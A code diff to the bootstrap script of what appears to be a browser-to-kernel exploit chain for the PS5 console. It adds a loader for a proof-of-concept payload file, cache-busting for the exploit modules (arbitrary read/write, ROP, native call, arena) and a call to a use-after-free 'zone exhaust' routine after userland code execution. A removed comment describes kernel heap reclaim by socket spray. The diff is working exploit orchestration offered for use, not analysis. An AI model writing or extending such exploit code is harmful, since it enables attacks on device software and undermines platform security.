@@ -57,41 +57,50 @@ function load_script(src) {
     document.head.appendChild(script);
   });
 }
+
+async function fetch_poc_source() {
+  const name =
+    typeof globalThis.POC_SCRIPT === 'string' && globalThis.POC_SCRIPT ? globalThis.POC_SCRIPT : 'payload.js';
+  const response = await fetch(`src/poc/${name}?v=${CACHE_TAG}`);
+  if (!response.ok) throw new Error('POC_FETCH_' + response.status);
+  globalThis.POC_SOURCE = await response.text();
+  globalThis.POC_SOURCE_NAME = name;
+}
 //#endregion
 
 //#region Bootstrap
 async function main() {
-  await load_script('src/core.js');
+  // Cache-bust every asset: the Guide caches repeated asset URLs across
+  // page loads AND reboots, so a static URL silently serves a stale file
+  // after edits (proven 2026-12-09: patched boot.js never took effect).
+  await load_script('src/core.js?v=' + Date.now());
   logger.init();
 
   version.init();
 
   if (version.console !== 5) throw new Error(`Unsupported console ${version.console}`);
 
-  await load_script(`src/firmware/offsets/${FW_VERSION}.js`);
+  await load_script(`src/firmware/offsets/${FW_VERSION}.js?v=${Date.now()}`);
   if (typeof OFFSETS === 'undefined' || OFFSETS.firmware !== FW_VERSION) {
     throw new Error(`Offsets do not match firmware ${FW_VERSION}`);
   }
   if (OFFSETS.calibrated === false) {
     logger.info(`offsets: placeholder values for ${FW_VERSION}`);
   }
-  await load_script(`src/firmware/calibration/${FW_VERSION}.js`);
+  await load_script(`src/firmware/calibration/${FW_VERSION}.js?v=${Date.now()}`);
   if (typeof GEOMETRY === 'undefined' || GEOMETRY.firmware !== FW_VERSION) {
     throw new Error(`Calibration does not match firmware ${FW_VERSION}`);
   }
   if (!GEOMETRY.calibrated) {
     logger.info(`geometry: placeholder values for ${FW_VERSION}`);
   }
-  await load_script('src/firmware/impl.js');
-  await load_script('src/webkit/arw.js');
-  await load_script('src/native/boot.js');
-  await load_script('src/native/rop.js');
-  await load_script('src/native/call.js');
-  await load_script('src/native/arena.js');
-  await load_script('src/userland.js');
-
-  // NOTE: WebSocket zone-exhaust removed (PS5 WebView rejects WS to self-signed cert: ok=0 err=100).
-  // For kernel reclaim: reboot the console (cold UMA zones) then the batch's socket spray lands.
+  await load_script('src/firmware/impl.js?v=' + Date.now());
+  await load_script('src/webkit/arw.js?v=' + Date.now());
+  await load_script('src/native/boot.js?v=' + Date.now());
+  await load_script('src/native/rop.js?v=' + Date.now());
+  await load_script('src/native/call.js?v=' + Date.now());
+  await load_script('src/native/arena.js?v=' + Date.now());
+  await load_script('src/userland.js?v=' + Date.now());
 
   const result = await arw_main();
 
@@ -101,6 +110,16 @@ async function main() {
   }
 
   logger.info(`pid = ${result.verdict}`);
+  if (typeof uaf_exhaust === 'function') {
+    try {
+      uaf_exhaust();
+    } catch (error) {
+      const msg = String((error && error.message) || error);
+      logger.error('UAF_ERR ' + msg);
+      beacon('UAF', 'CTX_ERR|' + msg.slice(0, 80));
+      flush_beacons();
+    }
+  }
 }
 //#endregion
 
